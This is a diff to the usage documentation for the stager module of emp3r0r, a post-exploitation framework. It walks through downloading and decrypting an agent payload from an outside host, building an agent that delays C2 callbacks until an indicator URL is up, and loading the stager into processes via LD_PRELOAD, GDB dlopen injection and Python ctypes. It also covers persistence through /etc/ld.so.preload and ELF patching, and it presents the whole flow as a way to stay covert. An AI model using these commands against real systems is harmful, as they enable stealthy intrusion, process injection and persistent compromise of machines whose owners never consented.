@@ -28,34 +28,44 @@ The stager is configured via the `stager` module in the emp3r0r console.
 
 ## Usage
 
-1.  **Start the Listener**: Ensure you have an HTTP listener running that serves the encrypted agent payload. You can use the standalone listener tool `emp3r0r-listener`.
+1.  **Start the Listener**: Serve the encrypted agent payload (e.g., with `emp3r0r-listener`).
 2.  **Configure Stager**:
     ```bash
     use stager
     set DOWNLOAD_HOST 192.168.1.100
     set DOWNLOAD_PORT 8080
+    set DOWNLOAD_PATH /agent.enc
     set DOWNLOAD_KEY my_secret_key
     set BUILD_EXE no
+    set ARCH amd64
     run
     ```
-3.  **Deploy**: The stager binary will be generated (e.g., `stager.so` or `stager`). Upload it to the target machine.
+    Pair this with an agent built using conditional C2 flags so it only calls home when your indicator is up:
+    ```bash
+    generate --type linux_executable --arch amd64 \
+      --indicator https://example.com/ok.txt \
+      --indicator-wait-min 60 --indicator-wait-max 180
+    ```
+    (`--indicator-wait-max` must be > 0 to enable conditional C2; see `generate -h`).
+3.  **Deploy**: Upload `stager.so` (preferred) or `stager` to the target.
 4.  **Execute**:
     - **Shared Object (`.so`)**:
-      - **LD_PRELOAD** (Easiest): Inject into a benign process.
+      - **LD_PRELOAD** (easiest):
         ```bash
         LD_PRELOAD=./stager.so ls
         ```
-      - **GDB**: Use GDB to inject into a running process (requires `ptrace` capabilities).
+      - **GDB**: Inject into a running process (needs `ptrace`):
         ```bash
         gdb -n -q -batch -ex "attach <PID>" -ex "call dlopen(\"/path/to/stager.so\", 2)" -ex "detach" -ex "quit"
         ```
-      - **Language Runtimes**: Use Python, Perl, or Ruby to load the library.
+      - **Language runtimes**:
         ```bash
         python3 -c 'import ctypes; ctypes.CDLL("./stager.so")'
         ```
-      - **Persistence**: Add the path to `/etc/ld.so.preload` (requires root) to load it into every new process.
-      - **ELF Patching**: Use the `elf_patch` module in emp3r0r or tools like `patchelf` to add the stager as a dependency to a legitimate binary.
-    - **Executable**: Simply run it: `./stager`
+      - **Persistence**: Add to `/etc/ld.so.preload` (root) or patch a binary with `elf_patch`.
+    - **Executable**: Run directly: `./stager`
+
+With this flow, the stager decrypts in memory, launches the agent, and the agent waits on your indicator before calling C2, improving covertness.
 
 ## Manual Compilation
 
